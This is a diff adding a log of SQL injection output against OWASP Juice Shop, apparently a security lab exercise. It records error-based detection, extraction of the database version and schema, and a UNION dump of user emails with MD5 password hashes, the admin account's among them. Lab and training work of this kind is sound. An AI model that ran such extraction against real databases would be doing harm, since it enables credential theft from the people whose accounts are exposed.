@@ -1,0 +1,23 @@
+=== M1: error-based detection (SQLite error reflection) ===
+Error: SQLITE_ERROR: near "'%'": syntax error
+
+=== M2: error-based extraction: DB version ===
+Error: SQLITE_ERROR: JSON path error near '3.44.2'
+
+=== M3: error-based extraction: schema (sqlite_master) ===
+Error: SQLITE_ERROR: JSON path error near 'Users,sqlite_sequence,Addresses,Baskets,Products,BasketItems,Captchas,Cards,Challenges,ChallengeDependencies,Complaints,Deliveries,Feedbacks,Hints,ImageCaptchas,Memories,PrivacyRequests,Quantities,Recycles,SecurityQuestions,SecurityAnswers,Wallets'
+
+=== M4: error-based extraction: admin credentials ===
+email  : Error: SQLITE_ERROR: JSON path error near 'admin@juice-sh.op'
+hash   : Error: SQLITE_ERROR: JSON path error near '0192023a7bbd73250516f069df18b500'
+
+=== M5: UNION extraction (Burp Repeater equivalent) - all users emails + password hashes ===
+rows: 27
+  admin@juice-sh.op : 0192023a7bbd73250516f069df18b500
+  jim@juice-sh.op : e541ca7ecf72b8d1286474fc613e5e45
+  bender@juice-sh.op : 0c36e517e3fa95aabf1bbffc6744a4ef
+  bjoern.kimminich@gmail.com : 6edd9d726cbdc873c539e41ae8757b8c
+  ciso@juice-sh.op : 861917d5fa5f1172f931dc700d81a8fb
+  support@juice-sh.op : 3869433d74e3d0c86fd25562f836bc82
+  morty@juice-sh.op : f2f933d0bb0ba057bc8e33b8ebd6d9e8
+  mc.safesearch@juice-sh.op : b03f4b0ba8b458fa0acdc02cdb953bc8
